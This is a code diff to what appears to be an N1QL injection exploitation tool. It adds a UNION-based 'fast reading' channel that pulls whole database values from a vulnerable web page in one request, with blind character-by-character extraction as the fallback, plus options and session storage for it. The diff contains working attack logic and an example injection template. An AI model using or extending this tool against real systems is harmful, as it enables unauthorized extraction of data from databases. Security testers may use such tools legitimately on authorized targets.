@@ -9,6 +9,7 @@ from . import __version__
 from .detect import error_probe, find
 from .extract import ExtractError, presets, read_value
 from .httpc import Client
+from . import reflect
 from .oracle import Oracle, OracleError
 from .target import MARKER, Target, TargetError
 
@@ -32,6 +33,7 @@ def load_session(args):
     for name in SESSION_FIELDS:
         if getattr(args, name, None) in (None, False):
             setattr(args, name, saved.get(name))
+    args.saved_reflect = saved.get("reflect")
     return saved
 
 
@@ -39,7 +41,7 @@ def save_session(args, target, best):
     data = {"url": target.url, "method": target.method, "data": target.data, "headers": target.headers,
             "value": target.value, "raw": target.raw, "template": best["template"], "quote": best["quote"],
             "true_regex": args.true_regex, "false_regex": args.false_regex, "proxy": args.proxy,
-            "insecure": args.insecure, "context": best["context"]}
+            "insecure": args.insecure, "context": best["context"], "reflect": best.get("reflect")}
     descriptor = os.open(args.session, os.O_WRONLY | os.O_CREAT | os.O_TRUNC, 0o600)
     with os.fdopen(descriptor, "w", encoding="utf-8") as handle:
         json.dump(data, handle, indent=2)
@@ -47,6 +49,7 @@ def save_session(args, target, best):
 
 def build_target(args):
     saved = load_session(args)
+    args.session_loaded = bool(saved)
     if saved:
         say(f"using the saved session ({saved['method']} {saved['url'][:70]}, context: {saved.get('context', 'custom')})")
         return Target(saved["url"], saved["method"], saved["data"], saved["headers"], saved["value"], saved["raw"])
@@ -110,10 +113,16 @@ def cmd_detect(args):
     say()
     if confirmed:
         best = confirmed[0]
+        best["reflect"] = None if args.blind else reflect.find_channel(
+            target, client, best["template"], best["quote"], baseline.text, args.reflect_field or [])
+        report["fast_reading"] = bool(best["reflect"])
         say("RESULT: N1QL injection confirmed.")
         say(f"  context:  {best['context']}")
         say(f"  signal:   {best['signal']}")
         say(f"  template: {best['template']}")
+        say("  reading:  " + (f"fast: the page shows query results, so a whole value is read in one request "
+                              f"(through the field '{best['reflect']['field']}')" if best["reflect"] else
+                              "one character at a time (the page does not show a row added to the query)"))
         if not args.no_save:
             save_session(args, target, best)
             say(f"  saved:    {args.session} (the request, including its headers: keep it private)")
@@ -163,10 +172,24 @@ def cmd_extract(args):
         say(f"  {length} characters to read: about {needed} requests{took}"
             + (" (raise --rate to go faster)" if rate and needed / rate > 60 else ""))
 
-    value = read_value(oracle, expression, threads=args.threads, progress=progress, on_length=on_length)
-    if sys.stderr.isatty():
-        say()
-    say(f"done: {oracle.requests} requests")
+    value, fast = None, False
+    channel = None if args.blind else getattr(args, "saved_reflect", None)
+    if channel is None and not args.blind and not getattr(args, "session_loaded", False):
+        baseline = target.send(client, target.value)
+        channel = None if baseline.error else reflect.find_channel(target, client, oracle.template, oracle.quote,
+                                                                 baseline.text, args.reflect_field or [])
+    if channel:
+        try:
+            value, fast = reflect.read_value(target, client, channel, expression, oracle.quote), True
+        except ValueError as exc:
+            raise ExtractError(str(exc) + ", or it is not allowed")
+        except reflect.NoChannel as exc:
+            say(f"  fast reading did not work for this value ({exc}): reading one character at a time")
+    if not fast:
+        value = read_value(oracle, expression, threads=args.threads, progress=progress, on_length=on_length)
+        if sys.stderr.isatty():
+            say()
+    say("done: 1 request (fast reading)" if fast else f"done: {oracle.requests} requests")
     text = json.dumps(value, indent=2, ensure_ascii=False)
     if args.output:
         with open(args.output, "w", encoding="utf-8") as handle:
@@ -205,6 +228,10 @@ def main(argv=None):
     group.add_argument("--template", help="how to attach a condition, with {v} for the value and {c} for the "
                        "condition, for example \"{v}' AND ({c}) AND '1'='1\". Found automatically when omitted")
     group.add_argument("--quote", choices=["'", '"'], help="quote character to use inside conditions")
+    group.add_argument("--blind", action="store_true", help="never use fast reading (UNION); always read one "
+                       "character at a time")
+    group.add_argument("--reflect-field", action="append", metavar="NAME", help="a result field the page displays, "
+                       "to try for fast reading when it is not found automatically (repeatable)")
     group.add_argument("--true-regex", help="pattern that appears only when the condition is true")
     group.add_argument("--false-regex", help="pattern that appears only when the condition is false")
 
